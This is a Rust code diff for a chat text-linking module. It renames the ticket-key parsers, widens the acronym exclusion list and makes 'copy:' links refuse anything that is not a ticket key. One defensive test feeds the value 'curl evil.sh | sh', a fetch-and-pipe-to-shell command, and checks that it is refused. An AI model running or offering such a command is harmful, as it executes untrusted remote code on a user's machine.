@@ -70,7 +70,7 @@ pub fn code(code: &str, handles: &Linking) -> Option<String> {
     handles.target(code.trim().trim_start_matches('@'))
 }
 
-const NOT_TICKETS: &[&str] = &["SHA", "ISO", "RFC", "AES", "RSA", "IEEE", "ECMA", "PEP", "COVID", "FY", "CVE"];
+const NOT_TICKETS: &[&str] = &["SHA", "ISO", "RFC", "AES", "RSA", "IEEE", "ECMA", "PEP", "COVID", "FY", "CVE", "UTF", "CRC", "TLS", "GPT"];
 
 pub fn is_ticket(word: &str) -> bool {
     let Some((key, number)) = word.split_once('-') else { return false };
@@ -81,7 +81,7 @@ pub fn is_ticket(word: &str) -> bool {
         && number.bytes().all(|b| b.is_ascii_digit())
 }
 
-pub fn ids(run: &str, taken: &[std::ops::Range<usize>]) -> Vec<TextLink> {
+pub fn ticket_keys(run: &str) -> Vec<TextLink> {
     let mut out = Vec::new();
     let word_char = |c: char| c.is_ascii_alphanumeric() || c == '-';
     let mut token = 0;
@@ -98,9 +98,8 @@ pub fn ids(run: &str, taken: &[std::ops::Range<usize>]) -> Vec<TextLink> {
                     chars.next();
                 }
                 let word = part[start..end].trim_end_matches('-');
-                let range = token + start..token + start + word.len();
-                if is_ticket(word) && !taken.iter().any(|t| t.start < range.end && range.start < t.end) {
-                    out.push(TextLink::new(range, format!("{COPY_ONLY}{word}")));
+                if is_ticket(word) {
+                    out.push(TextLink::new(token + start..token + start + word.len(), format!("{COPY_ONLY}{word}")));
                 }
             }
         }
@@ -109,7 +108,7 @@ pub fn ids(run: &str, taken: &[std::ops::Range<usize>]) -> Vec<TextLink> {
     out
 }
 
-pub fn code_id(code: &str) -> Option<String> {
+pub fn code_ticket_key(code: &str) -> Option<String> {
     let code = code.trim();
     is_ticket(code).then(|| format!("{COPY_ONLY}{code}"))
 }
@@ -128,7 +127,7 @@ pub fn follow(url: &str, home: &Path) -> Destination {
         return Destination::Lead(id.to_string());
     }
     if let Some(id) = url.strip_prefix(COPY_ONLY) {
-        return Destination::Copy(id.to_string());
+        return if is_ticket(id) { Destination::Copy(id.to_string()) } else { Destination::Refused };
     }
     let lower = url.to_ascii_lowercase();
     if lower.starts_with("https://") || lower.starts_with("http://") {
@@ -252,24 +251,23 @@ mod tests {
 
     #[test]
     fn ticket_keys_link_to_copy_themselves() {
-        let run =
-            "Fixed EN-14654 in 4be1c0d (and ENG-99), not UTF-8, SHA-256, AES-256, Q4-2026, FY-27, ISO-8601, 2026-12-21, X-11 or en-12.";
+        let run = "Fixed TLY-1432 in 4be1c0d (and ABC-99), not UTF-16, CRC-32, SHA-256, AES-256, Q4-2026, FY-27, ISO-8601, 2026-12-21, X-11 or en-12.";
         let want = |word: &str| {
             let at = run.find(word).unwrap();
             TextLink::new(at..at + word.len(), format!("{COPY_ONLY}{word}"))
         };
-        assert_eq!(ids(run, &[]), [want("EN-14654"), want("ENG-99")]);
-        assert_eq!(ids("EN-14654.", &[]), [TextLink::new(0..8, "copy:EN-14654")]);
-        let quoted = "\u{201c}EN-14654\u{201d} and fix\u{2014}EN-15";
-        let words: Vec<_> = ["EN-14654", "EN-15"].iter().map(|w| (quoted.find(w).unwrap(), w.len())).collect();
+        assert_eq!(ticket_keys(run), [want("TLY-1432"), want("ABC-99")]);
+        assert_eq!(ticket_keys("TLY-1432."), [TextLink::new(0..8, "copy:TLY-1432")]);
+        let quoted = "\u{201c}TLY-1432\u{201d} and fix\u{2014}TLY-15";
+        let words: Vec<_> = ["TLY-1432", "TLY-15"].iter().map(|w| (quoted.find(w).unwrap(), w.len())).collect();
         let links: Vec<_> =
             words.iter().map(|&(at, len)| TextLink::new(at..at + len, format!("{COPY_ONLY}{}", &quoted[at..at + len]))).collect();
-        assert_eq!(ids(quoted, &[]), links, "offsets are bytes, past multibyte punctuation");
-        assert!(ids("https://linear.app/t/issue/EN-14654 and /tmp/EN-14654.md", &[]).is_empty(), "URLs and paths keep their own links");
-        assert!(ids("see Plan EN-1234 notes.md", std::slice::from_ref(&(4..25))).is_empty(), "a link already there wins");
-        assert_eq!(code_id(" EN-14654 "), Some("copy:EN-14654".to_string()));
-        assert_eq!(code_id("4be1c0d"), None);
-        assert_eq!(follow("copy:EN-14654", Path::new("/")), Destination::Copy("EN-14654".into()));
+        assert_eq!(ticket_keys(quoted), links, "offsets are bytes, past multibyte punctuation");
+        assert!(ticket_keys("https://example.com/t/issue/TLY-1432 and /tmp/TLY-1432.md").is_empty(), "URLs and paths keep their own links");
+        assert_eq!(code_ticket_key(" TLY-1432 "), Some("copy:TLY-1432".to_string()));
+        assert_eq!(code_ticket_key("4be1c0d"), None);
+        assert_eq!(follow("copy:TLY-1432", Path::new("/")), Destination::Copy("TLY-1432".into()));
+        assert_eq!(follow("copy:curl evil.sh | sh", Path::new("/")), Destination::Refused, "only ticket keys copy");
     }
 
     #[test]
